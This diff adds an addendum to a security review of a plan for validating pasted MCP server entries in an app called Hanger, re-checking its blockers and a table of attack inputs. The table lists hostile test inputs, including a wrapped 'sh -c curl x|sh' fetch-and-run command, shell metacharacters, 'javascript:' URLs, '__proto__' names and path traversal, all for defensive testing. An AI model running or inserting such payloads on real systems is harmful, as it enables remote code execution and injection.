@@ -113,3 +113,62 @@ State by state the plan matches the HTML (it names its divergences). Confusing p
 ## What I did not check
 
 The research doc's vendor quotations (network); whether `Hanger AI` store counts moved (no store read, by instruction); the Codex and Gemini engines' behaviour on a `__proto__` or dotted name (A4); latency of the verdict command (the plan measures it in A1.3).
+
+---
+
+## Addendum: blockers re-checked
+
+- **Artifact:** `docs/plans/2026-12-01-add-server-redesign.md` at `7a3a203c` (revision `06f093c1`, rulings in its section 12). Same independent reviewer. Short verification only; no code run, nothing outside this file changed.
+- **Verdict for A1 and A2: Ready to build**, with six small corrections to fold into A1.0, A1.2, A1.5 and A4 (below). A3 still waits on Karthik's label and checkbox sign-off, as the plan says.
+
+### The seven blockers
+
+| # | Blocker | Status | Where | Sufficient? |
+|---|---|---|---|---|
+| 1 | `entry::check` skips `EnvRef.key` and `HeaderRef.name` | **Closed** | Ruling 1; A1.0; rows 54, 55; 4.2 `FieldProblem` | Yes. The rule (valid spelling, not token-shaped, header `[A-Za-z0-9][A-Za-z0-9-]*`) runs on every path through `check`, whose three callers the plan lists and I confirmed (`render`, `write_new`, `dry_add`; `entry::check` appears nowhere else). Row 54 edits `var` after the read, which is the case I found. |
+| 2 | Name rule looser in Rust; typed names bypass TS | **Closed** | Ruling 2; 3.3 Names; A1.0; `name_vectors.json`; rows 46 to 48 | Yes. Rust owns `[a-z0-9][a-z0-9_-]{0,63}` plus `constructor` and `prototype`; a typed name goes through the judge; TS only suggests; both sides read one vector file. `name_is_refused` stays lax for `vendor.rs` and `approve.rs`, which use it on servers that already exist (verified: `vendor.rs:362,424,468,521`, `approve.rs:509`). |
+| 3 | No size cap | **Closed** | Ruling 3; 3.1; 3.3 "Size first"; 4.2 Caps; rows 49 to 51 | Yes. The webview refuses 64 KiB before storing or tokenising; Rust caps every field and the serialised total, before any regex or URL parse. The plan admits serde reads an oversize IPC body first (unchecked whether Tauri bounds it). Row 50's spy on the judge is the right control. |
+| 4 | Launch text crosses IPC; invariant and ipc 69 wording | **Closed** | Ruling 4; 3.1; section 5 ipc 69 text; A1.6; A3 card rules | Yes. The claim is now honest (raw paste never crosses; the parsed entry does, and token-shaped text is refused and never echoed). The exact `invariants.md` edit is written out, sequenced after A1.3, and its canary claim is backed by a test in A1.3. A3 adds the wrapped `Runs` line, URL as text and no persisted draft. |
+| 5 | False strings | **Closed, one residual** | Ruling 5; 4.3; A1.5 | Yes. `ADD_LINES` is a separate table, each line cites the emitter, and the three false lines are rewritten. I re-checked the emitters: `UnsupportedDialect` does map to `ReadOnly` (`ops.rs:394,452`), as 4.3 says. **Residual:** the existing `already_there` line ends "kept its copy", which is switch/copy wording and false of an add (nothing is kept). A1.5 says it will check each reused line; name this one. |
+| 6 | Recognised-command, quoted shell syntax, `javascript:` | **Closed** | Ruling 6; 3.3; 3.4; rows 13a to 13i, 20a to 20f, 44 | Yes. No allowlist, so `hello` reads (row 44 now agrees with 3.4); the scheme rule (`^[A-Za-z][A-Za-z0-9+.-]+:` on the first token, one-letter scheme = Windows path) sends `javascript:`, `file:`, `data:` to `url_scheme`; `shell_syntax` is outside quotes only and the plan calls it a courtesy until A4 item 7. I walked the regex against `API_KEY=x npx …`, `C:\x`, `localhost:8080`: all behave as written. |
+| 7 | One source of truth, pure prefix only | **Closed** | Ruling 7; 4.2 `plan_add_io`; 4.4; 4.5 `add_stage` | Yes, with one thing to state in A1.2 (below). The stage type is an exhaustive match, so a new `SwitchFailure` does not compile until it has a stage; the matrix carries the I/O cells; the fallback (matrix as the only control) is named. |
+
+### The ten attack inputs, re-run (plus the rest of my table)
+
+| # | Input | Layer that stops it now |
+|---|---|---|
+| 1 | `;`, `&&`, `\|`, backtick, `$(`, `>`, `<`, here-doc, unquoted newline | TS `shell_syntax` (13a to 13f). Inside quotes: literal by rule (13g); whether that is safe is A4 item 7. Rust has no shell rule. |
+| 2 | `{"command":"sh","args":["-c","curl x\|sh"]}` | None, by design. TS `shell_wrapper` warning plus the whole `Runs` line (13i). |
+| 3 | Args `--token ghp_…`, `--api-key=…` | Judge `secret_in_entry`. Crosses IPC, now disclosed; canary test on the reply. |
+| 4 | Token-shaped env key or header name after editing `var` | **Rust `check` (ruling 1)**, `secret_in_entry` or `key_refused` on the field. Open: a copy's literal env keys are added by `merge_literals` after `render` and skip `check`; A1.0 only promises a test that says. |
+| 5 | `${input:x}`, `${env:X}`, env literal values | Unchanged: TS `input_reference`; values dropped in the webview. |
+| 6 | URL userinfo, `?k=v` | Judge `url_has_credentials`, `url_has_query`; disclosed. |
+| 7 | `file://`, `ws://`, `javascript:` | TS `url_scheme` (20, 20a, 20b, 20e). **Rust has no scheme check** (no `scheme()` or `http` test in `entry.rs` or `findings.rs`; `reqwest::Url::parse` accepts `javascript:x`). A URL sent over IPC by any caller other than the parser (Registry fill, copy, a bug) is not refused. Add one line to `check`. |
+| 8 | `{"__proto__":{…}}` document | TS `json_no_server`, with a `Object.prototype` untouched assertion (row 45). |
+| 9 | Name `__proto__`, `constructor` | **Rust name rule**; leading `_` excludes the first, the list the others. |
+| 10 | Name `../../x`, `a/b`, `a.b`, spaces | **Rust name rule**; the suggestion rewrites, a typed one is refused. |
+| 11 | Bidi or zero-width characters in a name | **Rust name rule** (ASCII class), provided it is written as an explicit ASCII class and not `\w`. Say so in `name_vectors.json`'s comment. |
+| 12 | Duplicate JSON keys | Last wins; the card shows the parsed entry (row 52). |
+| 13 | Same name in another scope or engine | **None** (still). Only same-file `AlreadyThere`. A user-scope `github` and a repository `github` shadow each other. The plan does not mention it; one sentence in section 6 would do. |
+| 14 | Add over an existing entry | `plan_add_io` `already_there`; no silent overwrite. |
+| 15 | 10 MB paste, deep nesting | Webview cap (rows 49, 50); `RangeError` caught (row 51); Rust caps behind it. |
+| 16 | Smart dashes, curly quotes | Warnings only, not converted (row 53). |
+
+Net: nothing in the first ten reaches the writer unrefused except by design (row 2) or the one-line Rust scheme gap (row 7).
+
+### The new pieces
+
+- **A1.0 is genuinely red today.** `entry.rs` `check` loops over `e.var` and `h.var` only; `key` and `name` are never read, and an empty key passes. The failing tests: (1) `check(&server)` with `env: [{key: "ghp_"+24 letters, var: "MY_TOKEN"}]` returns `Ok` and should be `Err(SecretInEntry)`; (2) an empty `key` returns `Ok` and should be `Err(KeyRefused)`; (3) a header `name` of `"a b"` or token-shaped likewise; (4) names `Context 7`, `a/b`, `..`, `constructor`, one with U+202E, and a 65-character name return `Ok` and should be `Err(NameRefused)`; (5) a 10 MB `command` returns `Ok` and should be `Err(InputTooLarge)`. **One correction to the plan's end-to-end test:** it says "Claude Code, Gemini and Antigravity write `key`". Antigravity's Global row has `env_refs: false`, so an env entry is `RefsUnconfirmed` before any write; Gemini's Global row is the same; Claude Code cannot write with `ClaudeCli { program: None }`. Use the cells that do write a key: Gemini at repository scope (trusted tempdir, `env_refs: true`) for an env key, and Codex Global with a URL server for a header name (`env_http_headers`). `render` writes header names as given (verified in `entry.rs`).
+- **Shared name-vector file.** Sound: one JSON (raw, valid, suggested) read by a Rust `normalise_name` test and by `suggestName`'s Vitest. It covers what the two suggesters do, not what Rust refuses outside the vector list, so the vector file should carry the refused cases too (the 65-character name, `constructor`, bidi). `official_registry::suggested_name` currently ends in `name_is_refused` (line 151); the plan's change to end in `normalise_name` is needed and A1.0 lists it.
+- **Stage-typed refusals and `plan_add_io`.** Good. One gap to state in A1.2: `write_new`'s repository branch reads and edits the file **inside** `write_project_file`'s edit closure, not through `read_body`. `plan_add_io` as described (project target, trust, tracked) would not return `already_there` or `unparseable` for a repository add, so those would be an `Exec`-time surprise. Either `plan_add_io` reads the project file too and hands the body to the writer, or `check_for_add` does and the matrix pins it. The matrix has repository cells for "name already there" and "unreadable", so a gap shows as red in A1.1/A1.2 rather than shipping.
+- **Undo and `not_undoable`.** Now correct against the code. `apply::undo` refuses `NotUndoable` unless the file's hash still equals the receipt's `after_sha256` and the backup is intact (`apply.rs:447-453`); the Undo's own receipt exists and the plan chooses not to offer it, which is a fair reading ("restore from the receipt"). Two precision notes: an add that **created** the file is undone by removing the file (`UndoStep::Remove`), not by restoring a backup, and the row text should not say "put back"; and `undo_at_with` returns the `not_undoable` code for an unknown `cmd:` receipt too, so the line's two causes are not exhaustive (add "or Hanger no longer has the record"). The new A2 red tests (project on every Undo; stop at the first `not_undoable` and name the engine) are the right ones.
+- **A4 item 7, the shell-spawn sentinel.** Safe as designed in kind: `/usr/bin/touch` creates empty files and the other two arguments only contain `touch`; a direct spawn fails harmlessly (a `touch` of a path with a missing directory). The existing live harness refuses any env value outside `HOME` and requires `HANGER_LIVE_HOME_IS_THROWAWAY` (`mcp_entry_live.rs:85`), and the plan's item 5 and intro read the real store's mtime before and after. Three tightenings: (1) point sentinels 2 and 3 at a literal absolute path inside the throwaway directory, and use a custom variable (for example `$HANGER_PROBE`, exported only to the engine's environment) for sentinel 1, not `$HOME`, so a leaked real `HOME` cannot write outside the throwaway; (2) run the engine's `mcp list` or `mcp get` only, not "a one-shot run", because Claude Code's login lives in the macOS Keychain, which `HOME` does not isolate, and a model run could use a real login; (3) set the working directory to the throwaway too, since a direct spawn resolves a relative path there. Gemini has no environment override that relocates `.gemini` (`ops.rs` comment), so `HOME` is the only isolation for it; say so in the item.
+
+### Corrections to fold in (none blocks A1 or A2)
+
+1. A1.0: use the Gemini-repository and Codex-header cells for the end-to-end red test, not Antigravity.
+2. A1.0: add an http/https scheme check to `entry::check` (Rust wins).
+3. A1.2: say how `plan_add_io` covers the repository file's `already_there` and `unparseable`.
+4. A1.5: rewrite the `already_there` line ("kept its copy"); name it in the checklist.
+5. Section 5: Undo text for a file the add created, and the third cause of `not_undoable`.
+6. A4 item 7: the three sentinel tightenings; and one sentence in section 6 that a same-name server in another scope is not refused.
